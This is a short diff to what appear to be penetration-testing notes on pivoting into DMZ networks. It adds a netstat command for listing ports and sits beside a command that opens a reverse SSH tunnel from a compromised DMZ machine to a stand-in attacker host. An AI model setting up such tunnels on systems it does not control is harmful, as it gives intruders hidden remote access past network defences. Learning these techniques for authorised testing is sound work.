@@ -4,6 +4,9 @@
 * Attacker traffics ====> port 8080 of attacker =====> SSH reverse shell =======> auto-select port in victim PC (based on application protocol).
 
 ## Connect to DMZ networks via compromised DMZ PC
+To check for listening port
+* `netstat -lntp`
+
 **In victim DMZ PC**, to create reverse SSH tunnel from compromised DMZ PC (port 22) to attacker PC (port 2222)
 * `ssh -f -N root@attacker-ip -R 2222:127.0.0.1:22`
 * Port 2222 is listening port in attacker
